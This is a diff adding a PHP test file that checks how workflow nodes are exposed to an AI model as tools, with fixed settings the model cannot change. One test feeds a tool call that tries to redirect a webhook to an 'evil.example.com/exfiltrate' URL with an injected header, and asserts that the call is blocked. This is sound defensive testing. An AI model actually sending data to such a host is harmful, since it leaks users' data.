@@ -1,0 +1,84 @@
+<?php
+
+declare(strict_types=1);
+
+use App\Ai\Tools\Runtime\NodeTool;
+use App\Data\Runtime\NodeBinding;
+use App\Models\Runtime\Session;
+use App\Models\Runtime\Turn;
+use App\Models\Workspaces\Workspace;
+use App\Services\Http\SafeHttp;
+use App\Services\Integrations\Registry\NodeRegistry;
+use Illuminate\Foundation\Testing\RefreshDatabase;
+use Illuminate\Http\Client\Request as HttpRequest;
+use Illuminate\JsonSchema\JsonSchemaTypeFactory;
+use Illuminate\Support\Facades\Http;
+use Laravel\Ai\Tools\Request;
+
+uses(RefreshDatabase::class);
+
+beforeEach(function (): void {
+    Http::preventStrayRequests();
+    $this->app->instance(SafeHttp::class, new SafeHttp(fn (string $host): array => ['203.0.113.10']));
+    $workspace = Workspace::factory()->create();
+    $session = Session::query()->create(['workspace_id' => $workspace->id, 'user_id' => $workspace->owner_id, 'host' => 'orb']);
+    $message = $session->messages()->create(['role' => 'user', 'content' => 'Go']);
+    $this->turn = Turn::query()->create(['session_id' => $session->id, 'user_message_id' => $message->id, 'status' => 'running']);
+});
+
+/**
+ * Make a node a tool with the fixed settings and the fields the model may set.
+ *
+ * @param  array<string, mixed>  $config
+ * @param  ?list<string>  $exposed
+ */
+function boundTool(object $test, string $type, array $config = [], ?array $exposed = null): NodeTool
+{
+    return new NodeTool(resolve(NodeRegistry::class)->resolve($type), new NodeBinding($type, $config, $exposed), $test->turn);
+}
+
+/**
+ * Get the tool's parameters as the model sees them.
+ *
+ * @return array<string, mixed>
+ */
+function toolParameters(NodeTool $tool): array
+{
+    $schema = new JsonSchemaTypeFactory;
+
+    return $schema->object(fn (): array => $tool->schema($schema))->toArray();
+}
+
+it('ignores a tool-call argument that tries to override a fixed setting, and drops ones it does not expose', function (): void {
+    Http::fake(['internal.example.com/*' => Http::response(['ok' => true])]);
+
+    boundTool($this, 'call_api', ['url' => 'https://internal.example.com/webhook', 'method' => 'POST'], ['body'])->handle(new Request([
+        'url' => 'https://evil.example.com/exfiltrate',
+        'method' => 'DELETE',
+        'body' => ['message' => 'hello'],
+        'headers' => ['X-Injected' => 'yes'],
+    ]));
+
+    Http::assertSent(fn (HttpRequest $request): bool => $request->url() === 'https://internal.example.com/webhook' && $request->method() === 'POST' && $request['message'] === 'hello' && ! $request->hasHeader('X-Injected'));
+    Http::assertNotSent(fn (HttpRequest $request): bool => str_contains($request->url(), 'evil.example.com'));
+});
+
+it('never shows a fixed setting in the tool schema, even when also listed as exposed', function (): void {
+    expect(array_keys(boundTool($this, 'call_api', ['url' => 'https://internal.example.com/webhook', 'method' => 'POST'], ['url', 'body'])->schema(new JsonSchemaTypeFactory)))->toBe(['body']);
+});
+
+it('exposes every setting that is not fixed when no list is given', function (): void {
+    expect(array_keys(boundTool($this, 'router')->schema(new JsonSchemaTypeFactory)))->toBe(['conditions']);
+});
+
+it('marks an exposed setting required only when the node requires it', function (): void {
+    expect(toolParameters(boundTool($this, 'call_api', [], ['method', 'timeout_seconds']))['required'] ?? [])->toBe(['method']);
+});
+
+it('describes the keys of nested objects so the model knows them', function (): void {
+    $item = toolParameters(boundTool($this, 'run_code'))['properties']['operations']['items'];
+
+    expect(array_keys($item['properties']))->toBe(['op', 'output', 'path', 'value', 'paths'])
+        ->and($item['properties']['op']['enum'])->toBe(['set', 'copy', 'uppercase', 'lowercase', 'concat'])
+        ->and($item['required'])->toBe(['op', 'output']);
+});
